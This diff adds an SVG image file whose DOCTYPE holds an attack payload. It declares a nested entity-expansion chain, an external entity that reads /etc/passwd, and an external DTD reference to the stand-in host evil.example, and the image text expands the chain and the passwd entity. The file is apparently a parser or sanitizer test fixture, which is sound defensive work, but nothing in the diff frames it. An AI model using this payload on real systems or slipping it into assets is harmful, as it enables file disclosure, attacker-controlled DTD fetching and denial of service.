@@ -1,0 +1,9 @@
+<?xml version="1.0"?>
+<!DOCTYPE svg [
+<!ENTITY a "aaaaaaaaaa">
+<!ENTITY b "&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;">
+<!ENTITY c "&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;">
+<!ENTITY xxe SYSTEM "file:///etc/passwd">
+<!ENTITY ext SYSTEM "http://evil.example/ext.dtd">
+]>
+<svg xmlns="http://www.w3.org/2000/svg" width="10" height="10"><text>&c;&xxe;</text><path d="M0 0h10v10H0z"/></svg>
